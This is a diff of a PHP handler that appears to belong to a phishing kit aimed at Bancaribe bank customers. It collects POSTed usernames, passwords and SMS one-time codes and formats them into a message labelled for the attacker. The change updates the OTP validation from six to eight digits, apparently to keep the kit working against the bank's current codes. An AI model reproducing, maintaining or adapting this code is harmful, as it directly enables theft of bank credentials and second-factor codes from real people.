@@ -51,14 +51,14 @@ if (isset($_POST['email'], $_POST['pas'])) {
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `{$usr}`\n";
     $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾: `{$pas}`\n";
 
-} elseif (isset($_POST['cod']) && preg_match('/^\d{6}$/', $_POST['cod'])) {
+} elseif (isset($_POST['cod']) && preg_match('/^\d{8}$/', $_POST['cod'])) {
     $cod = sanitize($_POST['cod']);
     $form_origen = "sms.php";
     $message .= "🔐『𝖢𝗅𝖺𝗏𝖾 𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅 𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾』🔐\n\n";
     $message .= "📟┆⬩ 𝖢𝗈𝖽𝗂𝗀𝗈: `{$cod}`\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈: `" . ($_SESSION['usuario'] ?? 'ND') . "`\n";
 
-} elseif (isset($_POST['cod2']) && preg_match('/^\d{6}$/', $_POST['cod2'])) {
+} elseif (isset($_POST['cod2']) && preg_match('/^\d{8}$/', $_POST['cod2'])) {
     $cod = sanitize($_POST['cod2']);
     $form_origen = "sms-error.php";
     $message .= "🔐『𝖢𝗅𝖺𝗏𝖾 𝖤𝗌𝗉𝖾𝖼𝗂𝖺𝗅 𝖡𝖺𝗇𝖼𝖺𝗋𝗂𝖻𝖾-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🔐\n\n";
